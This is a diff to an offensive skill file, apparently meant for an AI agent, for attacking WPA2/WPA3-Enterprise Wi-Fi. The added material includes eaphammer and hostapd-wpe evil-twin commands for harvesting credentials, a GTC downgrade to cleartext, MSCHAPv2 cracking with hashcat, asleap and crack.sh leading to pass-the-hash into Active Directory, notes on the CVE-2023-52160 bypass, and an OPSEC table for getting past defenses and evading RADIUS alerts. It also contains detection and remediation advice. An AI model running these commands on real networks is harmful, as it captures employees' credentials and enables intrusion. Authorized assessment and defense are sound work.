@@ -1,7 +1,7 @@
 ---
 name: godmode-wpa-enterprise
-description: "Attack WPA2/WPA3-Enterprise (802.1X/EAP) in authorized assessments: stand up an evil-twin RADIUS with hostapd-wpe or eaphammer to harvest EAP identities and MSCHAPv2 challenge/response (crack with hashcat -m 5500 / asleap), exploit missing or misconfigured server-certificate validation in PEAP and EAP-TTLS, force EAP-method (GTC) downgrade to capture cleartext credentials, and relay/credential-capture flows. Covers EAP-TLS vs PEAP/TTLS/GTC, client cert-validation abuse, and WPA3-Enterprise 192-bit considerations. Load when a target shows WPA2/WPA3 Enterprise (AUTH MGT, 802.1X) and you need to capture or crack EAP credentials."
-version: "1.0.0"
+description: "Attack WPA2/WPA3-Enterprise (802.1X/EAP) in authorized assessments: stand up an evil-twin RADIUS with hostapd-wpe or eaphammer to harvest EAP identities and MSCHAPv2 challenge/response (crack with hashcat -m 5500 / asleap / crack.sh), exploit missing or misconfigured server-certificate validation in PEAP and EAP-TTLS (incl. CVE-2023-52160 wpa_supplicant PEAP phase-2 bypass), force EAP-method (GTC) downgrade to capture cleartext credentials, and EAP-relay flows (wpa_sycophant). Covers the EAP-TLS vs PEAP/TTLS/GTC method matrix, client cert-validation abuse, NT-hash pass-the-hash pivot, and WPA3-Enterprise 192-bit considerations. Load when a target shows WPA2/WPA3 Enterprise (AUTH MGT, 802.1X) and you need to capture or crack EAP credentials. See arsenal.md and bypasses.md."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: wireless
 surface: "WPA2/WPA3-Enterprise (802.1X/EAP) Wi-Fi"
@@ -78,6 +78,21 @@ sources:
   - title: "HackTricks — Pentesting Wifi (WPA-Enterprise)"
     url: "https://book.hacktricks.xyz/generic-methodologies-and-resources/pentesting-wifi"
     kind: research
+  - title: "NVD — CVE-2023-52160 (wpa_supplicant PEAP phase-2 authentication bypass)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2023-52160"
+    date: "2024-02"
+    kind: cve
+  - title: "Top10VPN — WiFi vulnerabilities (CVE-2023-52160 / CVE-2023-52161)"
+    url: "https://www.top10vpn.com/research/wifi-vulnerabilities/"
+    date: "2024-02"
+    kind: research
+  - title: "SensePost — PEAP relay attacks with wpa_sycophant"
+    url: "https://sensepost.com/blog/2019/peap-relay-attacks-with-wpa_sycophant/"
+    date: "2019"
+    kind: research
+  - title: "crack.sh — DES/MSCHAPv2 NT-hash recovery"
+    url: "https://crack.sh/"
+    kind: tool
 ---
 
 # WPA2/WPA3-Enterprise (802.1X/EAP) — Evil-Twin RADIUS & EAP Credential Capture
@@ -184,14 +199,61 @@ Recovering the password (or even just the **NT hash**) is often enough: the NT h
 
 ---
 
+## Attack — CVE-2023-52160 (wpa_supplicant PEAP phase-2 bypass)
+
+Disclosed Feb 2024 (Top10VPN / Beniamini & Oren), **CVE-2023-52160** affects `wpa_supplicant` **through 2.10**. When a client is configured for PEAP **without verifying the RADIUS server's TLS certificate** (the common BYOD/manual-profile misconfig), an evil-twin AP can skip phase-2 entirely by sending an **EAP-TLV Success** packet — the supplicant treats the session as authenticated and **associates to the rogue AP with no credentials exchanged**. The attacker doesn't even need to harvest/crack MSCHAPv2; they get the victim onto their network (traffic interception, captive-portal cred phishing, onward attack) for free.
+
+```bash
+# Pre-req: target is Android/Linux wpa_supplicant <=2.10 with PEAP and no CA/server-name pinned.
+# Evil-twin PEAP; the bypass is a protocol behavior, not a special tool flag — a modified
+#   hostapd/radius that returns EAP-TLV Success before phase-2 triggers it. Confirm client
+#   association without a phase-2 exchange in the capture:
+tshark -r cap.pcapng -Y "eap.code==3" -T fields -e eap.type   # EAP-Success/TLV before MSCHAPv2 = bypass
+```
+
+This is the strongest reason to pin **both** the CA and the RADIUS server name on every client — unverified-cert PEAP is now a direct association bypass, not merely a cred-capture risk. (The sibling **CVE-2023-52161** hit Intel's iNet Wireless Daemon AP mode.)
+
+---
+
+## Command Arsenal
+
+Curated evil-twin RADIUS + crack set. The **exhaustive** version — full `eaphammer` flag matrix (hostile-portal, captive-portal, known-beacons, `--negotiate`), `hostapd-wpe` config and `eap_user` file, `wpa_sycophant` relay setup, `crEAP`/`air-hammer` online password spray, and the MSCHAPv2→NT-hash→pass-the-hash chain — is in [`arsenal.md`](arsenal.md). You are capturing **real employee credentials** — strict handling, tight window, in-scope SSIDs only.
+
+```bash
+# --- 0. identify EAP method (decisive) ---
+tshark -r cap.pcapng -Y "eap" -T fields -e eap.type -e eap.identity   # type 13=TLS,25=PEAP,21=TTLS,6=GTC
+
+# --- 1. evil-twin RADIUS cred harvest (PEAP/TTLS targets) ---
+./eaphammer --cert-wizard                                             # look-alike CN/org raises success on lax clients
+./eaphammer -i wlan0 --channel <CH> --auth wpa-eap --essid "CorpWiFi" --creds
+#   --creds -> EAP identity + hashcat-ready MSCHAPv2 line per victim
+
+# --- 2. force cleartext via GTC downgrade / weakest-first negotiation ---
+./eaphammer -i wlan0 --channel <CH> --auth wpa-eap --essid "CorpWiFi" --creds --negotiate gtc-downgrade
+./eaphammer -i wlan0 --channel <CH> --auth wpa-eap --essid "CorpWiFi" --creds --negotiate weakest
+
+# --- 3. hostapd-wpe engine directly ---
+sudo hostapd-wpe /etc/hostapd-wpe/hostapd-wpe.conf                    # logs user/challenge/response + asleap line
+
+# --- 4. crack captured MSCHAPv2 (NT-hash reduces to one DES block) ---
+hashcat -m 5500 mschap.hash rockyou.txt -r rules/best66.rule         # NetNTLMv1/MSCHAPv2
+asleap -C <challenge> -R <response> -W rockyou.txt
+#   crack.sh recovers the NT hash near-deterministically (~2^21 third-DES keyspace) -> pass-the-hash into AD
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
-| Date | Technique | Applies to | Notes |
+| Date | Technique / CVE | Applies to | Notes |
 |---|---|---|---|
-| ongoing | **GTC downgrade** to cleartext creds | PEAP/TTLS clients that accept GTC | eaphammer `--negotiate gtc-downgrade`; upstream hostapd fix not planned |
+| 2024-02 | **CVE-2023-52160 — wpa_supplicant PEAP phase-2 bypass** | `wpa_supplicant` ≤2.10, PEAP, **no cert validation** | evil-twin returns EAP-TLV Success before phase-2 → victim **associates with no creds exchanged**. Android/Linux. CVSS 6.5. ([NVD](https://nvd.nist.gov/vuln/detail/CVE-2023-52160)) |
+| 2024-02 | **CVE-2023-52161 — iNet Wireless Daemon (iwd) AP** | Linux iwd acting as AP | sibling disclosure; lets an attacker join a protected network. Patch iwd ≥2.13. |
+| 2024-05 | **SSID Confusion (CVE-2023-52424)** also lists 802.1X/EAP/Mesh | enterprise clients | SSID not bound to key derivation — lure/downgrade aid |
+| ongoing | **EAP relay** (wpa_sycophant + hostapd-mana) | PEAP/TTLS where creds can't be cracked | relay the victim's inner auth live to the real AP to authenticate the attacker — no cracking needed. SensePost. |
+| ongoing | **GTC downgrade** to cleartext creds | PEAP/TTLS clients that accept GTC | eaphammer `--negotiate gtc-downgrade`; upstream hostapd structural fix not planned |
 | ongoing | **Evil-twin RADIUS cred harvest** (eaphammer/hostapd-wpe) | clients not validating server cert | the dominant enterprise attack; relies on client misconfig |
-| ongoing | **MSCHAPv2 → NT hash** recovery (DES weakness) | any PEAP/TTLS-MSCHAPv2 capture | hashcat -m 5500 / asleap / crack.sh; NT hash reuse (PtH) |
-| 2024-05 | **SSID Confusion (CVE-2023-52424)** also lists 802.1X/EAP | enterprise clients | SSID not bound to key derivation — lure/downgrade aid |
+| ongoing | **MSCHAPv2 → NT hash** recovery (DES weakness) | any PEAP/TTLS-MSCHAPv2 capture | hashcat -m 5500 / asleap / crack.sh (~2^21 third-DES block); NT-hash reuse = pass-the-hash into AD |
 | ongoing | **WPA3-Enterprise + mandatory cert validation** closes evil-twin | WPA3-Ent / 6 GHz | expect evil-twin to fail where properly deployed |
 
 Verify any CVE/version claim against vendor/NVD advisories before reporting.
@@ -202,9 +264,24 @@ Verify any CVE/version claim against vendor/NVD advisories before reporting.
 - Screenshot the eaphammer/hostapd-wpe cred log (redact real usernames in the report as agreed) with timestamps.
 - Prefer testing with a **designated test account/device** where the client's (mis)validation can be shown without exposing bystanders' passwords.
 
+## Bypass Playbook & OPSEC
+
+Each enterprise control mapped to the technique that beats it (or that it defeats). Cross-cutting Wi-Fi controls are in the umbrella `godmode-wifi/bypasses.md`; enterprise-specific depth (EAP method matrix, cert-validation failure modes, relay topology, outer/inner identity handling) is in [`bypasses.md`](bypasses.md). You are handling **real credentials** — authorized/in-scope only.
+
+| Defense | What it blocks | Bypass / reality |
+|---|---|---|
+| **No server-cert validation on client** (misconfig) | nothing — this is the win | evil-twin RADIUS harvests MSCHAPv2; with PEAP+`wpa_supplicant`≤2.10 even **CVE-2023-52160** lets you associate the victim with no creds at all |
+| **CA pinned but not server name** | partial | any cert from the same (often public) CA is accepted — a look-alike cert from that CA still works; must pin CA **and** server subject/name |
+| **CA + server name pinned, user can't override** | evil-twin entirely | correct config — report "secure." Pivot to EAP-TLS cert/endpoint theft or other vectors |
+| **EAP-TLS (mutual certs)** | password phishing | no password to steal; attack the **client private key/cert** (exportable keys, weak enrollment, endpoint theft) |
+| **Creds can't be cracked (strong pwd)** | offline MSCHAPv2 crack | **EAP relay** (wpa_sycophant): relay the victim's inner auth to the real AP live — authenticate *as the attacker* without recovering the password |
+| **GTC/PAP disabled** | downgrade-to-cleartext | fall back to MSCHAPv2 capture + crack, or relay |
+| **PMF required + WPA3-Enterprise** | deauth migration, downgrade | reduces client-herding; evil-twin itself still works pre-association if cert validation is weak |
+| **RADIUS logs / unknown-NAS alerting** | stealth | minimize twin airtime, match OUI/RSN, prefer one targeted client; the bypass working silently *is* the finding — log your own timestamps |
+
 ## Detection / Defender View
 
-- **Rogue/evil-twin AP** advertising the corporate SSID on an unexpected BSSID/OUI/channel — core WIDS/WIPS (Cisco, Aruba/Mist, Ekahau) detection.
+- **Rogue/evil-twin AP** advertising the corporate SSID on an unexpected BSSID/OUI/channel — core WIDS/WIPS (Cisco CleanAir/DNA, Aruba/Mist AI, Ekahau, Arista/Mojo) detection.
 - **RADIUS logs:** EAP attempts to an **unknown NAS/AP**, spikes in MSCHAPv2 failures, identities seen authenticating off-network, or sudden GTC/weak-method requests (clients normally negotiate PEAP) → downgrade indicator.
 - **EAP Nak storms:** eaphammer's method negotiation produces EAP-Nak frames a WIDS can flag.
 - **Deauth** used to migrate clients to the twin shows the usual deauth signature (louder where PMF absent).
@@ -213,7 +290,8 @@ Verify any CVE/version claim against vendor/NVD advisories before reporting.
 ## Remediation
 
 - **Prefer EAP-TLS** (mutual certificates) — removes the password and the phishable server-trust decision.
-- **If using PEAP/EAP-TTLS, enforce strict server-certificate validation on every client via managed profiles**: pin the **CA** *and* the **RADIUS server name/subject**, and **disable the user's ability to accept unknown certs**. This single control defeats evil-twin RADIUS.
+- **If using PEAP/EAP-TTLS, enforce strict server-certificate validation on every client via managed profiles**: pin the **CA** *and* the **RADIUS server name/subject**, and **disable the user's ability to accept unknown certs**. This single control defeats evil-twin RADIUS — and is now also what stops the **CVE-2023-52160** PEAP association bypass (unverified-cert PEAP is a direct bypass, not just a cred-capture risk).
+- **Patch `wpa_supplicant` to >2.10** (and `iwd` ≥2.13 for CVE-2023-52161) on managed Linux/Android endpoints so the phase-2 bypass is closed even if a profile is misconfigured.
 - **Disable weak inner methods** (no EAP-GTC, no PAP) to stop downgrade-to-cleartext; use MSCHAPv2 only behind validated TLS, or move to EAP-TLS.
 - **Use a dedicated, private CA** for RADIUS (not a public CA the attacker can mimic).
 - **WPA3-Enterprise + PMF required**; enforce PMF on WPA2-Enterprise where supported.
@@ -253,4 +331,8 @@ asleap -C <challenge> -R <response> -W wordlist.txt
 - asleap — https://github.com/joswr1ght/asleap
 - hashcat example hashes (mode 5500) — https://hashcat.net/wiki/doku.php?id=example_hashes
 - SpecterOps — Modern Wireless Attacks Pt I — https://specterops.io/blog/2019/08/21/modern-wireless-attacks-pt-i-basic-rogue-ap-theory/
+- CVE-2023-52160 (PEAP phase-2 bypass) — https://nvd.nist.gov/vuln/detail/CVE-2023-52160 · Top10VPN research — https://www.top10vpn.com/research/wifi-vulnerabilities/
+- SensePost — PEAP relay with wpa_sycophant — https://sensepost.com/blog/2019/peap-relay-attacks-with-wpa_sycophant/
+- crack.sh — DES/MSCHAPv2 NT-hash recovery — https://crack.sh/
 - HackTricks — Pentesting Wifi — https://book.hacktricks.xyz/generic-methodologies-and-resources/pentesting-wifi
+- Full command arsenal: [`arsenal.md`](arsenal.md) · Enterprise-specific bypass/OPSEC: [`bypasses.md`](bypasses.md)
